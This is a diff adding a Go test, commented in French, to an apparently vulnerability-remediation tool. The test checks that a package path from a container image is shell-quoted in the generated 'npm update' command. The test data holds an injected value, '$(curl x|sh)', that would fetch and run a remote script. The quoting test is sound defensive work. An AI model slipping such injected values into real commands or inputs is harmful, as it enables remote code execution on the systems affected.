@@ -61,3 +61,20 @@ func TestActionsGoDaemonInNodeModules(t *testing.T) {
 		t.Fatalf("geste : %q, pertinentes %d, étapes %q", a.Title, a.Relevant, a.Steps)
 	}
 }
+
+// Le nom du paquet npm vient d'un chemin de l'image : la commande à copier ne l'exécute pas.
+func TestActionsGoBinaryCommandQuoted(t *testing.T) {
+	ctx := context.Background()
+	st := openTest(t)
+	must(t, st.ReplacePackages(ctx, "image:site", []Pkg{
+		{Ecosystem: "Go", Name: "stdlib", Version: "1.20.7", Location: "app/node_modules/$(curl x|sh)/bin/x"},
+	}, ""))
+	must(t, st.SyncTargets(ctx, "vps1", []Target{{ID: "vps1/container:site", Kind: "container", Name: "site", Image: "site:abc", Source: "image:site", CoolifyGit: "moi/site", Project: "site"}}, ""))
+	must(t, st.UpsertVuln(ctx, Vuln{ID: "GO-2024-2687", Severity: "HIGH", Score: 7.5}))
+	must(t, st.SetPackageVulns(ctx, PkgKey{"Go", "stdlib", "1.20.7"}, []PkgVuln{{VulnID: "GO-2024-2687", Fixed: "1.21.9"}}))
+	plan, err := st.Actions(ctx, "", "")
+	must(t, err)
+	if len(plan.Actions) != 1 || plan.Actions[0].Command != `npm update '$(curl x|sh)'` {
+		t.Fatalf("gestes : %+v", plan.Actions)
+	}
+}
